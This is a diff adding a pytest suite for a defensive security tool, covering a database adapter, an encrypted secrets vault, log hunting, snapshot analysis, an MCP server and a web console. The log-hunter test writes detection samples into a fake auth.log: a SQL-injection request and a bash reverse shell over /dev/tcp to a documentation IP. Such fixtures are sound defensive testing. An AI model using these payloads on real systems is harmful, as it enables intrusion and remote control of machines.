@@ -1,0 +1,257 @@
+"""Standalone test suite for Enixera-Sec-Bot (BYODB, EnvVault, LogHunter, MCP, Console)."""
+
+from __future__ import annotations
+
+import json
+import threading
+import urllib.request
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from pathlib import Path
+from typing import Any
+
+from click.testing import CliRunner
+
+from enixera_sec_bot.cli import cli
+from enixera_sec_bot.core.db_adapter import (
+    HttpNoSqlDbAdapter,
+    SqliteDbAdapter,
+    dispatch_webhook_alert,
+    get_db_adapter,
+)
+from enixera_sec_bot.core.env_vault import EnvVault
+from enixera_sec_bot.core.log_hunter import scan_log_paths
+from enixera_sec_bot.core.log_watcher import RealTimeLogWatcher
+from enixera_sec_bot.core.snapshot_analyzer import analyze_snapshot
+from enixera_sec_bot.mcp_server import handle_jsonrpc
+from enixera_sec_bot.web_console import create_server
+
+
+def test_sqlite_byodb_adapter_roundtrip(tmp_path: Path) -> None:
+    db_file = tmp_path / "state.db"
+    adapter = SqliteDbAdapter(db_file)
+    h0 = adapter.health()
+    assert h0["ok"] is True
+    assert h0["backend"] == "sqlite"
+
+    srv = adapter.save_server(
+        {
+            "env_id": "env_prod_01",
+            "name": "Prod-Web-01",
+            "host": "10.10.0.5",
+            "ssh_port": 22,
+            "ssh_user": "ubuntu",
+            "server_profile": "linux-server",
+            "active": True,
+        }
+    )
+    assert srv["ok"] is True
+
+    scan = adapter.save_scan(
+        {
+            "scan_id": "scan_001",
+            "hostname": "prod-web-01",
+            "server_profile": "linux-server",
+            "risk_score": 42,
+            "grade": "C",
+            "findings_count": 1,
+            "severity_counts": {"high": 1},
+        },
+        findings=[
+            {
+                "id": "SSH-01",
+                "severity": "high",
+                "tactic": "Initial Access",
+                "title": "PasswordAuthentication enabled",
+                "technique_ids": ["T1110"],
+                "evidence": "sshd_config: PasswordAuthentication yes",
+            }
+        ],
+    )
+    assert scan["ok"] is True
+    assert scan["alerts_saved"] == 1
+    assert len(adapter.list_scans()) == 1
+    assert len(adapter.list_alerts()) == 1
+    assert adapter.health()["counts"] == {"servers": 1, "scans": 1, "alerts": 1}
+
+
+def test_http_nosql_and_webhook_adapters(monkeypatch: Any) -> None:
+    received: list[tuple[str, str, dict[str, Any]]] = []
+
+    class MockSink(BaseHTTPRequestHandler):
+        def log_message(self, fmt: str, *args: Any) -> None:
+            return
+
+        def do_GET(self) -> None:
+            if self.path == "/health":
+                body = json.dumps({"ok": True}).encode()
+                self.send_response(200)
+                self.send_header("Content-Type", "application/json")
+                self.send_header("Content-Length", str(len(body)))
+                self.end_headers()
+                self.wfile.write(body)
+
+        def _capture(self, method: str) -> None:
+            n = int(self.headers.get("Content-Length", "0"))
+            payload = json.loads(self.rfile.read(n).decode("utf-8"))
+            received.append((method, self.path, payload))
+            body = json.dumps({"ok": True}).encode()
+            self.send_response(200)
+            self.send_header("Content-Type", "application/json")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def do_PUT(self) -> None:
+            self._capture("PUT")
+
+        def do_POST(self) -> None:
+            self._capture("POST")
+
+    srv = HTTPServer(("127.0.0.1", 0), MockSink)
+    port = srv.server_address[1]
+    t = threading.Thread(target=srv.serve_forever, daemon=True)
+    t.start()
+    try:
+        adapter = HttpNoSqlDbAdapter(base_url=f"http://127.0.0.1:{port}", token="demo-token")
+        assert adapter.health()["ok"] is True
+        res = adapter.save_server({"env_id": "srv1", "name": "Demo", "password": "must-not-leak"})
+        assert res["ok"] is True
+        # Ensure password key was stripped before HTTP PUT
+        put_payload = received[0][2]["doc"]
+        assert "password" not in put_payload
+
+        monkeypatch.setenv("ENIXERA_ALERT_WEBHOOK_URL", f"http://127.0.0.1:{port}/webhook")
+        wh = dispatch_webhook_alert("secbot.alert", {"severity": "critical", "title": "Test Alert"})
+        assert wh["ok"] is True
+        assert any(path == "/webhook" for _, path, _ in received)
+    finally:
+        srv.shutdown()
+        srv.server_close()
+
+
+def test_env_vault_encryption_and_postman_roundtrip(tmp_path: Path) -> None:
+    vault = EnvVault(tmp_path / "vault")
+    created = vault.upsert_environment(
+        {
+            "name": "Staging-API",
+            "server": {
+                "host": "10.20.30.40",
+                "ssh_port": 2222,
+                "ssh_user": "deploy",
+                "auth_type": "password",
+                "ssh_password": "SuperSecretPassword123!",
+                "server_profile": "web-api",
+                "os_type": "linux",
+            },
+            "variables": [
+                {"key": "APP_DIR", "value": "/srv/api", "type": "default", "enabled": True},
+                {"key": "API_TOKEN", "value": "tok_live_999", "type": "secret", "enabled": True},
+            ],
+        }
+    )
+    # Plaintext password must NOT appear on disk
+    vault_raw = (tmp_path / "vault" / "environments.json").read_text(encoding="utf-8")
+    assert "SuperSecretPassword123!" not in vault_raw
+    assert "tok_live_999" not in vault_raw
+
+    # Template resolution works
+    resolved = vault.resolve_template("ssh {{SSH_USER}}@{{SERVER_HOST}} -p {{SSH_PORT}} {{APP_DIR}}", created["id"])
+    assert "deploy@10.20.30.40 -p 2222 /srv/api" in resolved
+
+    # Export masked Postman JSON & re-import
+    pm = vault.export_postman_environment(created["id"], redact_secrets=True)
+    assert pm["_postman_variable_scope"] == "environment"
+    reimported = vault.import_postman_environment(pm)
+    assert reimported["name"] == "Staging-API"
+
+
+def test_log_hunter_and_realtime_watcher(tmp_path: Path, monkeypatch: Any) -> None:
+    monkeypatch.setenv("ENIXERA_STATE_DB", str(tmp_path / "state.db"))
+    log_file = tmp_path / "auth.log"
+    log_file.write_text(
+        "Dec 02 10:00:01 srv sshd[123]: Failed password for invalid user admin from 203.0.113.55 port 55412 ssh2\n"
+        "Dec 02 10:00:02 srv nginx: GET /index.php?id=1 UNION SELECT password FROM users HTTP/1.1\n"
+        "Dec 02 10:00:03 srv bash: bash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n",
+        encoding="utf-8",
+    )
+    hunt = scan_log_paths([str(log_file)], enrich_catalog=False)
+    assert hunt["findings_count"] >= 2
+
+    watcher = RealTimeLogWatcher(paths=[log_file], persist_db=True)
+    hits = watcher.poll_once()
+    assert len(hits) >= 2
+    assert len(get_db_adapter("sqlite").list_alerts()) >= 2
+
+
+def test_snapshot_analyzer_offline() -> None:
+    snap = {
+        "hostname": "edge-node-01",
+        "os": "linux",
+        "ss_listening": "tcp LISTEN 0 128 0.0.0.0:6379 0.0.0.0:* users:((\"redis-server\",pid=99,fd=6))\n",
+        "sshd_config": "PermitRootLogin yes\nPasswordAuthentication yes\n",
+    }
+    res = analyze_snapshot(snap, server_profile="linux-server")
+    assert res["ok"] is True
+    assert res["risk"]["risk_score"] > 0
+
+
+def test_scheduled_scan_versioning_and_byodb(tmp_path: Path, monkeypatch: Any) -> None:
+    from enixera_sec_bot.core.scheduler_runner import run_scheduled_scan
+
+    monkeypatch.setenv("ENIXERA_STATE_DB", str(tmp_path / "sched_state.db"))
+    r1 = run_scheduled_scan(server_profile="linux-server", out_dir=tmp_path / "reports", persist_db=True)
+    r2 = run_scheduled_scan(server_profile="linux-server", out_dir=tmp_path / "reports", persist_db=True)
+    assert r1["ok"] is True and r2["ok"] is True
+    assert r1["report_prefix"].endswith("_v1")
+    assert r2["report_prefix"].endswith("_v2")
+    assert r2["delta"]["has_previous"] is True
+    assert len(get_db_adapter("sqlite").list_scans()) == 2
+
+
+def test_mcp_jsonrpc_and_cli_version(tmp_path: Path, monkeypatch: Any) -> None:
+    monkeypatch.setenv("ENIXERA_STATE_DB", str(tmp_path / "mcp_state.db"))
+    init_resp = handle_jsonrpc({"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {}})
+    assert init_resp is not None
+    assert init_resp["result"]["serverInfo"]["name"] == "enixera-sec-bot"
+
+    tools_resp = handle_jsonrpc({"jsonrpc": "2.0", "id": 2, "method": "tools/list", "params": {}})
+    assert tools_resp is not None
+    assert len(tools_resp["result"]["tools"]) == 10
+
+    db_call = handle_jsonrpc(
+        {
+            "jsonrpc": "2.0",
+            "id": 3,
+            "method": "tools/call",
+            "params": {"name": "secbot_db_status", "arguments": {}},
+        }
+    )
+    assert db_call is not None
+    assert db_call["result"]["isError"] is False
+
+    runner = CliRunner()
+    res = runner.invoke(cli, ["--version"])
+    assert res.exit_code == 0
+    assert "enixera-sec-bot" in res.output
+
+
+def test_web_console_endpoints(tmp_path: Path, monkeypatch: Any) -> None:
+    monkeypatch.setenv("ENIXERA_STATE_DB", str(tmp_path / "web_state.db"))
+    srv, rt = create_server(host="127.0.0.1", port=0, vault_dir=str(tmp_path / "vault"))
+    port = srv.server_address[1]
+    t = threading.Thread(target=srv.serve_forever, daemon=True)
+    t.start()
+    try:
+        with urllib.request.urlopen(f"http://127.0.0.1:{port}/", timeout=5) as r:
+            html = r.read().decode("utf-8")
+            assert "ENIXERA-SEC-BOT SOC CONSOLE" in html
+            # Confirm zero header status pills
+            assert "SSE Live" not in html
+        with urllib.request.urlopen(f"http://127.0.0.1:{port}/api/db/status", timeout=5) as r:
+            data = json.loads(r.read().decode("utf-8"))
+            assert data["ok"] is True
+            assert data["backend"] == "sqlite"
+    finally:
+        rt.stop()
+        srv.shutdown()
+        srv.server_close()
